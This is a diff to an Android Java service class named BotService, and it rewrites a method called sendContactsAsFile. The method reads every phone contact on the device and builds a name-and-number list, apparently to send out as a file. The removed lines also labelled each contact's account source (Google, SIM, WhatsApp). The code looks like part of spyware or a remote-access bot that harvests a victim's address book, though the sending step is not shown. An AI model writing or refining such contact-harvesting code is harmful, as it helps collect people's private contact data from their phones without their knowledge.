@@ -134,33 +134,21 @@ public class BotService extends Service {
     private void sendContactsAsFile() {
         StringBuilder sb = new StringBuilder();
         Cursor c = getContentResolver().query(
-                ContactsContract.Data.CONTENT_URI, null, ContactsContract.Data.MIMETYPE + " = ?",
-                new String[]{ContactsContract.CommonDataKinds.Phone.CONTENT_ITEM_TYPE}, null);
+                ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                null, null, null, null);
 
         if (c != null) {
-            int nameIdx = c.getColumnIndex(ContactsContract.Data.DISPLAY_NAME_PRIMARY);
-            int numberIdx = c.getColumnIndex(ContactsContract.Data.DATA1);
-            int accountIdx = c.getColumnIndex(ContactsContract.Data.ACCOUNT_TYPE);
-
-            if (nameIdx == -1) nameIdx = c.getColumnIndex(ContactsContract.Data.DISPLAY_NAME);
+            int nameIdx = c.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME);
+            int numberIdx = c.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER);
 
             while (c.moveToNext()) {
-                String name = null, number = null, account = "Unknown";
+                String name = null, number = null;
                 try { name = c.getString(nameIdx); } catch (Exception ignored) {}
                 try { number = c.getString(numberIdx); } catch (Exception ignored) {}
-                try {
-                    String acc = c.getString(accountIdx);
-                    if (acc != null) {
-                        if (acc.contains("google")) account = "Google";
-                        else if (acc.contains("sim")) account = "SIM";
-                        else if (acc.contains("whatsapp")) account = "WhatsApp";
-                        else account = acc;
-                    }
-                } catch (Exception ignored) {}
 
                 sb.append("Name: ").append(name != null ? name : "No Name")
                   .append(" | Number: ").append(number != null ? number : "No Number")
-                  .append(" | Source: ").append(account).append("\n");
+                  .append("\n");
             }
             c.close();
         }
@@ -200,4 +188,4 @@ public class BotService extends Service {
     public IBinder onBind(Intent intent) { return null; }
     @Override
     public void onDestroy() { running = false; super.onDestroy(); }
-    }
+}
